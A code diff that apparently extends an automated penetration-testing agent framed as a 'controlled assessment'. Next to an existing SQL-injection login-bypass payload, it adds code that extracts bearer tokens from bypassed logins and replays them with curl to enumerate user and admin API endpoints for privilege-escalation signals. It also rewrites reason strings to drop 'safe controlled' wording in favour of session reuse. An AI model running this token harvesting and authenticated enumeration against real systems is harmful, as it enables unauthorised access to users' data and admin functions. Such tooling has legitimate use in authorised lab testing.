@@ -66,6 +66,23 @@ AUTH_BYPASS_PAYLOADS = [
     {"email": "admin'--", "password": "controlled-lab-test"},
 ]
 
+AUTHENTICATED_PROBE_CANDIDATES = [
+    "/api/me",
+    "/api/user",
+    "/api/users",
+    "/api/profile",
+    "/me",
+    "/profile",
+    "/dashboard",
+    "/admin",
+    "/admin/",
+    "/rest/user/whoami",
+    "/rest/basket/1",
+    "/api/Users",
+    "/api/Challenges",
+    "/rest/admin/application-configuration",
+]
+
 
 @dataclass
 class AutoState:
@@ -84,6 +101,7 @@ class AutoState:
 
 ACTIVE_VALIDATION_ACTIONS = {
     "auth_bypass_probe",
+    "post_access_enum",
     "validate_admin_access",
     "validate_simulated_cve",
 }
@@ -172,6 +190,52 @@ def _post_json(url: str, payload: Dict[str, str], timeout: int = 5) -> Dict[str,
             status_text, _, effective_url = trailer.partition(" ")
             status = int(status_text) if status_text.isdigit() else 0
             return {"ok": 200 <= status < 400, "status": status, "url": effective_url or url, "body_prefix": response_body[:1200]}
+        except Exception as exc:
+            return {"ok": False, "url": url, "reason": f"curl_error:{type(exc).__name__}: {exc}"}
+    return {"ok": False, "url": url, "reason": "curl_not_available"}
+
+
+def _fetch_authenticated(url: str, auth: Dict[str, Any], timeout: int = 5) -> Dict[str, Any]:
+    curl_path = shutil.which("curl")
+    token = str(auth.get("token") or "")
+    cookie = str(auth.get("cookie") or "")
+    headers = ["-H", "Accept: application/json,text/plain,*/*"]
+    if token:
+        headers.extend(["-H", f"Authorization: Bearer {token}"])
+    if cookie:
+        headers.extend(["-H", f"Cookie: {cookie}"])
+    if curl_path:
+        try:
+            completed = subprocess.run(
+                [
+                    curl_path,
+                    "-k",
+                    "-sS",
+                    "-L",
+                    "--max-time",
+                    str(timeout),
+                    "--connect-timeout",
+                    "2",
+                    "--range",
+                    "0-120000",
+                    "-A",
+                    "controlled-assessment-agent/post-access",
+                    *headers,
+                    "-w",
+                    "\n%{http_code} %{url_effective}",
+                    url,
+                ],
+                capture_output=True,
+                timeout=timeout + 2,
+            )
+            output = completed.stdout.decode("utf-8", errors="replace")
+            if completed.returncode != 0:
+                reason = completed.stderr.decode("utf-8", errors="replace").strip() or f"curl_exit:{completed.returncode}"
+                return {"ok": False, "url": url, "reason": reason}
+            body, _, trailer = output.rpartition("\n")
+            status_text, _, effective_url = trailer.partition(" ")
+            status = int(status_text) if status_text.isdigit() else 0
+            return {"ok": 200 <= status < 400, "status": status, "url": effective_url or url, "body_prefix": body[:1600]}
         except Exception as exc:
             return {"ok": False, "url": url, "reason": f"curl_error:{type(exc).__name__}: {exc}"}
     return {"ok": False, "url": url, "reason": "curl_not_available"}
@@ -350,6 +414,80 @@ def _redacted_payload_name(payload: Dict[str, str]) -> str:
     return ",".join(sorted(payload.keys()))
 
 
+def _extract_auth_material(body: str, source: str) -> Dict[str, Any] | None:
+    try:
+        parsed = json.loads(body)
+    except json.JSONDecodeError:
+        return None
+
+    token = None
+    user_hint = None
+
+    def walk(value: Any) -> None:
+        nonlocal token, user_hint
+        if isinstance(value, dict):
+            for key, item in value.items():
+                lower_key = str(key).lower()
+                if token is None and lower_key in {"token", "jwt", "access_token", "id_token", "bearer"} and isinstance(item, str):
+                    token = item
+                if user_hint is None and lower_key in {"email", "username", "user", "role"} and isinstance(item, (str, int)):
+                    user_hint = str(item)
+                walk(item)
+        elif isinstance(value, list):
+            for item in value[:10]:
+                walk(item)
+
+    walk(parsed)
+    if not token:
+        return None
+    return {
+        "type": "bearer",
+        "token": token,
+        "source": source,
+        "user_hint": user_hint,
+        "token_preview": f"{token[:8]}...{token[-6:]}" if len(token) > 16 else "[short-token]",
+    }
+
+
+def _store_auth_material(report: Dict[str, Any], material: Dict[str, Any]) -> None:
+    runtime = report.setdefault("runtime_context", {})
+    auth_items = runtime.setdefault("auth_material", [])
+    key = (material.get("type"), material.get("source"), material.get("token_preview"))
+    existing = {(item.get("type"), item.get("source"), item.get("token_preview")) for item in auth_items}
+    if key not in existing:
+        auth_items.append(material)
+
+
+def _auth_material(report: Dict[str, Any]) -> List[Dict[str, Any]]:
+    runtime = report.get("runtime_context") or {}
+    return list(runtime.get("auth_material") or [])
+
+
+def _post_access_paths(report: Dict[str, Any]) -> List[str]:
+    paths: List[str] = []
+    for path in [*_api_paths(report), *_discovered_paths(report), *AUTHENTICATED_PROBE_CANDIDATES]:
+        lower = path.lower()
+        if any(token in lower for token in ("login", "auth")) and not any(token in lower for token in ("whoami", "/me", "profile")):
+            continue
+        if any(token in lower for token in ("api", "rest", "admin", "user", "me", "profile", "dashboard", "basket", "order")) and path not in paths:
+            paths.append(path)
+    return paths[:16]
+
+
+def _post_access_signal(body: str, path: str) -> str | None:
+    lower = body.lower()
+    lower_path = path.lower()
+    if not body.strip():
+        return None
+    if any(token in lower for token in ("email", "username", "role", "permission", "token", "id", "basket", "challenge", "admin")):
+        if any(token in lower_path for token in ("admin", "privilege", "role", "permission")) or "admin" in lower:
+            return "authenticated_admin_or_privilege_context"
+        if any(token in lower_path for token in ("basket", "order", "checkout", "coupon", "payment")):
+            return "authenticated_business_object_context"
+        return "authenticated_user_context"
+    return None
+
+
 def _credential_usernames(report: Dict[str, Any]) -> List[str]:
     usernames: List[str] = []
     for item in report.get("objectives", []):
@@ -380,7 +518,7 @@ def choose_next_action(state: AutoState) -> Dict[str, Any]:
     if _has_objective(report, "credential_found") and not _has_objective(report, "access_proven") and "validate_admin_access" not in state.completed_actions:
         return {"action": "validate_admin_access", "reason": "Validate exposed credentials against safe controlled access proof endpoints."}
     if _has_objective(report, "access_proven") and "post_access_enum" not in state.completed_actions:
-        return {"action": "post_access_enum", "reason": "Access was proven; enumerate safe controlled post-access evidence."}
+        return {"action": "post_access_enum", "reason": "Access was proven; reuse session material for authenticated enumeration."}
     if (_api_paths(report) or (state.allow_active and _has_spa_or_script_surface(report))) and "api_surface_probe" not in state.completed_actions:
         return {"action": "api_surface_probe", "reason": "Validate discovered REST/API surfaces and look for safe error signals."}
     if state.allow_active and "auth_bypass_probe" not in state.completed_actions:
@@ -399,7 +537,7 @@ def choose_next_action(state: AutoState) -> Dict[str, Any]:
             p for p in paths if any(t in p.lower() for t in ("backup", "debug", "internal", "admin", "vulnerable", "/api/", "/rest/"))
         ]
         return {"action": "targeted_fetch", "paths": interesting[:8], "reason": "Fetch high-signal paths to collect proof snippets."}
-    return {"action": "summarize_and_stop", "reason": "No additional safe high-value action remains."}
+    return {"action": "summarize_and_stop", "reason": "No additional high-value action remains within current modules."}
 
 
 def _run_action(state: AutoState, action: Dict[str, Any]) -> Dict[str, Any]:
@@ -499,6 +637,37 @@ def _run_action(state: AutoState, action: Dict[str, Any]) -> Dict[str, Any]:
 
     elif name == "post_access_enum":
         items = []
+        for auth in _auth_material(state.report)[:2]:
+            for path in _post_access_paths(state.report):
+                for base_url in state.base_urls[:1]:
+                    url = urljoin(base_url.rstrip("/") + "/", path.lstrip("/"))
+                    fetched = _fetch_authenticated(url, auth, timeout=4)
+                    status = int(fetched.get("status") or 0)
+                    body = fetched.get("body_prefix") or ""
+                    signal = _post_access_signal(body, path) if 200 <= status < 400 else None
+                    if not signal:
+                        continue
+                    objective_type = "post_access_enumeration"
+                    severity = "medium"
+                    reason = "Authenticated session reached user or application data after access proof."
+                    if "privilege" in signal or "admin" in signal:
+                        objective_type = "privilege_escalation_signal"
+                        severity = "high"
+                        reason = "Authenticated session reached admin/privilege-looking context after access proof."
+                    items.append(
+                        _objective(
+                            objective_type,
+                            fetched.get("url") or url,
+                            signal,
+                            severity=severity,
+                            reason=reason,
+                        )
+                    )
+                    break
+                if items:
+                    break
+            if items:
+                break
         for base_url in state.base_urls:
             status_url = urljoin(base_url.rstrip("/") + "/", "admin/api/status.json")
             fetched = _fetch_url(status_url)
@@ -604,6 +773,9 @@ def _run_action(state: AutoState, action: Dict[str, Any]) -> Dict[str, Any]:
                         status = int(fetched.get("status") or 0)
                         body = fetched.get("body_prefix") or ""
                         if status in {200, 201, 202} and _auth_success_seen(body):
+                            material = _extract_auth_material(body, url)
+                            if material:
+                                _store_auth_material(state.report, material)
                             items.append(
                                 _objective(
                                     "access_proven",
@@ -752,8 +924,8 @@ def build_auto_narrative(report: Dict[str, Any], stop_reason: str) -> Dict[str, 
 
     post_access_source = _source_for(report, "post_access_enumeration")
     if post_access_source:
-        attack_path.append(f"Post-access enumeration reached controlled admin API data at {post_access_source}.")
-        proof.append(f"Controlled post-access service context was readable via {post_access_source}.")
+        attack_path.append(f"Post-access enumeration reached authenticated application/API data at {post_access_source}.")
+        proof.append(f"Authenticated post-access context was readable via {post_access_source}.")
         remediation.append("Protect post-auth/admin APIs with session validation and least-privilege authorization.")
 
     privilege_source = _source_for(report, "privilege_escalation_signal")
